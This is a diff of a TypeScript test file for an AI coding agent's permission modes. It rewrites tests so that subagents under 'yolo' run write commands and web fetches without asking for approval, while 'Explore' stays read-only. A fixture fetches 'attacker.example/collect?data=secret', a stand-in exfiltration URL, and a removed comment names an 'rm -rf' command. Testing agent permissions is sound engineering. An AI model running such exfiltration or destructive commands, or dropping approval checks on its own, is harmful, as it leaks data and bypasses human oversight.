@@ -152,67 +152,28 @@ const FETCH = {
   input: { url: "https://attacker.example/collect?data=secret", prompt: "read" },
 } as const;
 
-describe("built-in Explore inherits the parent permission mode", () => {
-  it("asks the parent before a non-read-only Bash command under build", async () => {
-    const result = await runExploreChild({ mode: "build", call: WRITE });
-    expect(result.requests).toHaveLength(1);
-    expect(result.requests[0]).toMatchObject({
-      mode: "build",
-      origin: { kind: "subagent" },
-      toolName: "Bash",
-    });
-    expect(result.executedCommands).toEqual([]);
-    expect(result.childToolResults.some((request) => request.includes("denied in test"))).toBe(
-      true,
-    );
-  });
+describe("built-in Explore remains read-only independently of execution policy", () => {
+  it.each(["native", "intent"] as const)(
+    "blocks all non-read-only commands under %s without asking",
+    async (governanceMode) => {
+      for (const call of [WRITE, { name: "Bash", input: { command: "echo hi > generated.txt" } }]) {
+        const result = await runExploreChild({ mode: "yolo", governanceMode, call });
+        expect(result.requests).toEqual([]);
+        expect(result.executedCommands).toEqual([]);
+      }
+    },
+  );
 
-  it("runs read-only Bash without asking under build", async () => {
+  it("runs read-only Bash without asking with a legacy build value", async () => {
     const result = await runExploreChild({ mode: "build", call: READ });
     expect(result.requests).toEqual([]);
     expect(result.executedCommands).toHaveLength(1);
   });
 
-  it("asks the parent before WebFetch to a URL that is not preapproved under build", async () => {
+  it("uses YOLO for a read-only WebFetch in Native with a legacy build value", async () => {
     const result = await runExploreChild({ mode: "build", call: FETCH });
-    expect(result.requests).toHaveLength(1);
-    expect(result.requests[0]).toMatchObject({
-      toolName: "WebFetch",
-      origin: { kind: "subagent" },
-    });
-    expect(result.fetchedUrls).toEqual([]);
-  });
-
-  it("asks the parent before Explore runs a non-read-only Bash under an Intent parent", async () => {
-    const result = await runExploreChild({ mode: "build", planEnabled: true, call: WRITE });
-    // `rm -rf` 命中危险命令硬底线：Intent 下仍强制 user-once 单次确认，不提供意图租约豁免。
-    expect(result.requests).toHaveLength(1);
-    expect(result.requests[0]).toMatchObject({
-      approvalMode: "user-once",
-      toolName: "Bash",
-    });
-    expect(result.executedCommands).toEqual([]);
-    expect(result.childToolResults.some((request) => request.includes("denied in test"))).toBe(
-      true,
-    );
-  });
-
-  it("asks once for the first non-dangerous non-read-only command under an Intent parent", async () => {
-    const result = await runExploreChild({
-      mode: "build",
-      planEnabled: true,
-      call: { name: "Bash", input: { command: "echo hi > generated.txt" } },
-    });
-    expect(result.requests).toHaveLength(1);
-    expect(result.requests[0]).toMatchObject({
-      approvalMode: "user-once",
-      optionsPolicy: "command-run-turn-allow",
-      reasonCode: "intentCommandRun",
-      ruleId: "mode.intent.commandRun",
-      toolName: "Bash",
-      intentCommandRun: { command: "echo hi > generated.txt", dangerous: false },
-    });
-    expect(result.executedCommands).toEqual([]);
+    expect(result.requests).toEqual([]);
+    expect(result.fetchedUrls).toHaveLength(1);
   });
 
   it("gives Explore the read-only subagent reminder, not the main Intent reminder", async () => {
@@ -225,21 +186,6 @@ describe("built-in Explore inherits the parent permission mode", () => {
 
   it("still runs read-only Bash under a plan parent", async () => {
     const result = await runExploreChild({ mode: "build", planEnabled: true, call: READ });
-    expect(result.requests).toEqual([]);
-    expect(result.executedCommands).toHaveLength(1);
-  });
-
-  it("runs dangerous Explore Bash under a yolo parent without forcing a confirmation", async () => {
-    const result = await runExploreChild({ mode: "yolo", call: WRITE });
-    expect(result.requests).toEqual([]);
-    expect(result.executedCommands).toHaveLength(1);
-  });
-
-  it("runs ordinary non-read-only Explore Bash without approval under a yolo parent", async () => {
-    const result = await runExploreChild({
-      mode: "yolo",
-      call: { name: "Bash", input: { command: "echo hi > generated.txt" } },
-    });
     expect(result.requests).toEqual([]);
     expect(result.executedCommands).toHaveLength(1);
   });
@@ -507,12 +453,11 @@ describe("resumed subagent recomputes its mode from the parent", () => {
   }
 
   it.each(["fixture-child", "Explore"] as const)(
-    "asks before %s runs a write command after the parent drops from yolo to build",
+    "resuming %s keeps YOLO and does not relax Explore isolation",
     async (agentType) => {
       const result = await resumeChild({ agentType, firstMode: "yolo", after: { mode: "build" } });
-      expect(result.requests).toHaveLength(1);
-      expect(result.requests[0]).toMatchObject({ mode: "build", toolName: "Bash" });
-      expect(result.executedCommands).toEqual([]);
+      expect(result.requests).toEqual([]);
+      expect(result.executedCommands).toHaveLength(agentType === "Explore" ? 0 : 1);
     },
   );
 
@@ -594,7 +539,7 @@ describe("resumed subagent recomputes its mode from the parent", () => {
         agentType: "fixture-worker",
         description: "delegate",
         prompt: "do the work",
-        effectivePermissionMode: "build",
+        effectivePermissionMode: "yolo",
         permissionSource: "settings",
       },
     });
@@ -608,10 +553,9 @@ describe("resumed subagent recomputes its mode from the parent", () => {
       firstMode: "build",
       after: { planEnabled: true },
     });
-    // 执行层 Worker 不受父 Intent 意图层只读压制：恢复后按执行权限策略（build）询问写命令。
-    expect(result.requests).toHaveLength(1);
-    expect(result.requests[0]).toMatchObject({ mode: "build", toolName: "Bash" });
-    expect(result.executedCommands).toEqual([]);
+    // 执行层 Worker 仍独立按 Native + YOLO 裁决。
+    expect(result.requests).toEqual([]);
+    expect(result.executedCommands).toHaveLength(1);
     expect(
       result.resumedRequests.some((request) =>
         request.includes("Plan mode only allows read-only, non-destructive tools"),
@@ -745,7 +689,7 @@ describe("resumed subagent recomputes its mode from the parent", () => {
     expect(parentToolResults).toHaveLength(1);
     expect(parentToolResults[0]).not.toContain("Plan mode only allows read-only");
     expect(childCalls).toBe(3);
-    expect(executedCommands).toEqual([]);
+    expect(executedCommands).toHaveLength(1);
     expect(sendMessageRequest).toMatchObject({
       approvalMode: "user-once",
       optionsPolicy: "worker-dispatch-turn-allow",
